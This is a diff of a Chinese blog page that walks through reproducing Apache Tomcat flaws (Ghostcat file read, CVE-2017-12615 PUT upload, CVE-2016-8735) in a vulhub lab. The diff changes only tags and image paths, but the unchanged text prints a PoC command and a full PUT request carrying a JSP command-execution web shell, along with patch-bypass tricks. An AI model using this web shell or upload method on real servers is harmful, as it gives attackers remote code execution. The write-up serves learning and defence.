@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,反序列化,tomcat,文件上传,文件包含," />
+    <meta name="keywords" content="漏洞复现,漏洞复现,GetShell," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -256,29 +256,29 @@
 <h5 id="漏洞影响范围"><a href="#漏洞影响范围" class="headerlink" title="漏洞影响范围"></a>漏洞影响范围</h5><p>Apache Tomcat 6<br>Tomcat 7系列 &lt;7.0.100<br>Tomcat 8系列 &lt; 8.5.51<br>Tomcat 9 系列 &lt;9.0.31</p>
 <h5 id="漏洞原理"><a href="#漏洞原理" class="headerlink" title="漏洞原理"></a>漏洞原理</h5><p>tomcat默认的conf&#x2F;server.xml中配置了2个Connector，一个为8080的对外提供的HTTP协议端口，另外一个就是默认的8009 AJP协议端口，两个端口默认均监听在外网ip。</p>
 <h5 id="漏洞利用脚本下载"><a href="#漏洞利用脚本下载" class="headerlink" title="漏洞利用脚本下载"></a>漏洞利用脚本下载</h5><p><a target="_blank" rel="noopener" href="https://github.com/nibiwodong/CNVD-2020-10487-Tomcat-Ajp-lfi-POC">https://github.com/nibiwodong/CNVD-2020-10487-Tomcat-Ajp-lfi-POC</a><br>使用<br>python2 poc.py -p 8009 -f “&#x2F;WEB-INF&#x2F;web.xml” 192.168.2.7<br>读取WEB-INF&#x2F;web.xml 文件内容</p>
-<p><img src="/images/notes/031/image-20210304105300000.png" alt="image-20210304105300000"></p>
+<p><img src="/images/notes/029/image-20210304105300000.png" alt="image-20210304105300000"></p>
 <h5 id="漏洞修复"><a href="#漏洞修复" class="headerlink" title="漏洞修复"></a>漏洞修复</h5><p>修改tomcat配置文件&#x2F;conf&#x2F;server.xml,对配置文件的端口进行注释</p>
-<p><img src="/images/notes/031/image-20210304105300001.jpg" alt="image-20210304105300001"></p>
+<p><img src="/images/notes/029/image-20210304105300001.jpg" alt="image-20210304105300001"></p>
 <h3 id="tomcat-任意文件上传（CVE-2017-12615）"><a href="#tomcat-任意文件上传（CVE-2017-12615）" class="headerlink" title="tomcat 任意文件上传（CVE-2017-12615）"></a>tomcat 任意文件上传（CVE-2017-12615）</h3><h4 id="漏洞简介："><a href="#漏洞简介：" class="headerlink" title="漏洞简介："></a>漏洞简介：</h4><p><em>2017年9月19日,<em>Apache Tomcat官方确认并修复了两个高危漏洞。</em></em><br>Apache Tomcat 7.0.0 - 7.0.79 版本存在远程代码执行漏洞（CVE-2017-12615）</p>
 <h5 id="触发条件："><a href="#触发条件：" class="headerlink" title="触发条件："></a>触发条件：</h5><p>tomcat 配置文件&#x2F;conf&#x2F;web.xml 将readonly由默认值true设置为false。（需要开启PUT 方法，默认关闭PUT）</p>
 <h5 id="危害"><a href="#危害" class="headerlink" title="危害:"></a>危害:</h5><p>通过put请求向服务器上传恶意jsp文件, 再通过jsp文件在服务器上执行任意代码。</p>
 <h5 id="影响范围：Apache-Tomcat-7-0-0-7-0-79"><a href="#影响范围：Apache-Tomcat-7-0-0-7-0-79" class="headerlink" title="影响范围：Apache Tomcat 7.0.0 - 7.0.79"></a>影响范围：Apache Tomcat 7.0.0 - 7.0.79</h5><h4 id="环境搭建："><a href="#环境搭建：" class="headerlink" title="环境搭建："></a>环境搭建：</h4><p>系统ubunt 16.04 (docker)<br>下载 vulhub 复现<br>进行vulhub-master&#x2F;tomcat&#x2F;CVE-2017-12615 文件目录，运行启动容器</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">cd vulhub-master/tomcat/CVE-2017-12615</span><br><span class="line">sudo docker-compose up -d</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/031/image-20210304091512000.png" alt="image-20210304091512000"></p>
+<p><img src="/images/notes/029/image-20210304091512000.png" alt="image-20210304091512000"></p>
 <p>访问ubuntu 8080端口服务，查看成功开启</p>
-<p><img src="/images/notes/031/image-20210304091512001.png" alt="image-20210304091512001"></p>
+<p><img src="/images/notes/029/image-20210304091512001.png" alt="image-20210304091512001"></p>
 <h4 id="漏洞利用"><a href="#漏洞利用" class="headerlink" title="漏洞利用"></a>漏洞利用</h4><p>0x01<br>使用put 方法提交请求，burp抓数据包，请求头协议修改为PUT ，上传jsp一句话</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><span class="line">PUT /1.jsp/ HTTP/1.1</span><br><span class="line">Host: xxx.xxx.xx.x</span><br><span class="line">User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:68.0) Gecko/20100101 Firefox/68.0</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span><br><span class="line">Accept-Language: en-US,en;q=0.5</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Connection: close</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">Cache-Control: max-age=0</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">Content-Length: 9</span><br><span class="line"></span><br><span class="line">&lt;%@ page import=&quot;java.io.*&quot; %&gt;</span><br><span class="line">  &lt;%</span><br><span class="line">  try &#123;</span><br><span class="line">  String cmd = request.getParameter(&quot;cmd&quot;);</span><br><span class="line">  Process child = Runtime.getRuntime().exec(cmd);</span><br><span class="line">  InputStream in = child.getInputStream();</span><br><span class="line">  int c;</span><br><span class="line">  while ((c = in.read()) != -1) &#123;</span><br><span class="line">  out.print((char)c);</span><br><span class="line">  &#125;</span><br><span class="line">  in.close();</span><br><span class="line">  try &#123;</span><br><span class="line">  child.waitFor();</span><br><span class="line">  &#125; catch (InterruptedException e) &#123;</span><br><span class="line">  e.printStackTrace();</span><br><span class="line">  &#125;</span><br><span class="line">  &#125; catch (IOException e) &#123;</span><br><span class="line">  System.err.println(e);</span><br><span class="line">  &#125;</span><br><span class="line">  %&gt;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/031/image-20210304091512002.png" alt="image-20210304091512002"></p>
+<p><img src="/images/notes/029/image-20210304091512002.png" alt="image-20210304091512002"></p>
 <p>带上密码进行访问，成功解析</p>
-<p><img src="/images/notes/031/image-20210304091512003.png" alt="image-20210304091512003"></p>
+<p><img src="/images/notes/029/image-20210304091512003.png" alt="image-20210304091512003"></p>
 <p>0x2</p>
 <h6 id="文件后缀加-结尾-上传（windows-下可用）"><a href="#文件后缀加-结尾-上传（windows-下可用）" class="headerlink" title="文件后缀加 . 结尾 上传（windows 下可用）"></a>文件后缀加 . 结尾 上传（windows 下可用）</h6><p>这里使用linux 环境，所以报错</p>
-<p><img src="/images/notes/031/image-20210304091512004.png" alt="image-20210304091512004"></p>
+<p><img src="/images/notes/029/image-20210304091512004.png" alt="image-20210304091512004"></p>
 <p>0x3<br>NTFS流 上传 t2.jsp::$DATA（对windows利用）</p>
-<p><img src="/images/notes/031/image-20210304091512005.png" alt="image-20210304091512005"></p>
+<p><img src="/images/notes/029/image-20210304091512005.png" alt="image-20210304091512005"></p>
 <p>额外<a target="_blank" rel="noopener" href="https://www.cnblogs.com/r00tuser/p/7569942.html">https://www.cnblogs.com/r00tuser/p/7569942.html</a> <strong>漏洞演绎:bypass 补丁（未复现）</strong><br><strong>内容：在各方大佬对官方的的补丁进行分析,fuzz之后，发现了在文件名后加多一个’&#x2F;‘ 或者’&#x2F;.’，可以直接bypass 补丁，攻击范围也从仅限于的windows扩展到windows和linux,漏洞影响版本也从仅影响7.x版本，直接日穿5.x到9.x所有版本。漏洞影响：版本：5.x-9.x平台：windows,linux</strong></p>
 <h3 id="tomcat反序列化漏洞-cve-2016-8735"><a href="#tomcat反序列化漏洞-cve-2016-8735" class="headerlink" title="tomcat反序列化漏洞(cve-2016-8735)"></a>tomcat反序列化漏洞(cve-2016-8735)</h3><h5 id="漏洞描述-1"><a href="#漏洞描述-1" class="headerlink" title="漏洞描述"></a>漏洞描述</h5><p>该漏洞与之前Oracle发布的 mxRemoteLifecycleListener 反序列化漏洞（CVE-2016-3427）相关，是由于使用了JmxRemoteLifecycleListener 的监听功能所导致。而在Oracle官方发布修复后，Tomcat未能及时修复更新而导致的远程代码执行。该漏洞所造成的最根本原因是Tomcat在配置JMX做监控时使用了 JmxRemoteLifecycleListener 的方法</p>
 <h5 id="漏洞影响范围-1"><a href="#漏洞影响范围-1" class="headerlink" title="漏洞影响范围"></a>漏洞影响范围</h5><p>ApacheTomcat 9.0.0.M1 到9.0.0.M11<br>ApacheTomcat 8.5.0 到8.5.6<br>ApacheTomcat 8.0.0.RC1 到8.0.38<br>ApacheTomcat 7.0.0 到7.0.72<br>ApacheTomcat 6.0.0 到6.0.47</p>
@@ -323,32 +323,14 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/">
-              #反序列化
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/tomcat/">
-              #tomcat
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">
-              #文件上传
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/">
-              #文件包含
+            <a href="/tags/GetShell/">
+              #GetShell
             </a>
           </span>
           
